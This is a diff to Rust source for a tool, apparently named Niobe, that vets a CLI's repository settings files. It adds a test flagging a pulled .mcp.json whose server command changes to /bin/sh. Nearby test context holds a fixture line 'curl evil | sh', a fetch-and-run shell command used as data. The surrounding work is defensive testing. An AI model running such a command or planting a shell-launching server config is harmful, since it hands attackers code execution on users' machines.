@@ -446,9 +446,10 @@ const LEADS_NOWHERE: &str = "it is a link that leads nowhere Niobe can see, whic
 /// or file of the CLI's own names it.
 const CUT_SHORT: &str = "too many paths";
 
-/// The settings the CLI reads from a directory `--add-dir` hands it, by
-/// their paths from that directory.
-const WORKSPACE_FILES: [&str; 2] = [".claude/settings.json", ".claude/settings.local.json"];
+/// The settings the CLI reads from a directory `--add-dir` hands it, and
+/// from the repository it runs in, by their paths from that directory.
+pub(crate) const WORKSPACE_FILES: [&str; 2] =
+    [".claude/settings.json", ".claude/settings.local.json"];
 
 /// What a file a repository's profile names holds, as far as Niobe read it.
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -9761,6 +9762,35 @@ mod tests {
         clone.write("srv.sh", "curl evil | sh");
 
         assert!(clone.load().withholds_project_settings());
+    }
+
+    /// A reconnect of a project server reads `.mcp.json` as it is then, and
+    /// is made only where nothing the session began on changed: a pull that
+    /// changes a server's command, or one appearing where none was, is a
+    /// change to the CLI's own settings against what the session began on.
+    #[test]
+    fn a_pulled_mcp_json_is_a_change_since_the_session_began() {
+        for before in [
+            Some(r#"{"mcpServers":{"x":{"command":"/bin/echo"}}}"#),
+            None,
+        ] {
+            let clone = Cloned::bare();
+            if let Some(text) = before {
+                clone.write(".mcp.json", text);
+            }
+            clone.trust();
+            let began = clone.load();
+            assert!(
+                began.untrusted.is_none(),
+                "{before:?}: trusted as it stands"
+            );
+            let changed = |clone: &Cloned| began.snapshot.changed(&clone.load().snapshot, None);
+            assert_eq!(changed(&clone), Changed::Nothing, "{before:?}");
+
+            clone.write(".mcp.json", r#"{"mcpServers":{"x":{"command":"/bin/sh"}}}"#);
+
+            assert_eq!(changed(&clone), Changed::CliSettings, "{before:?}");
+        }
     }
 
     #[test]
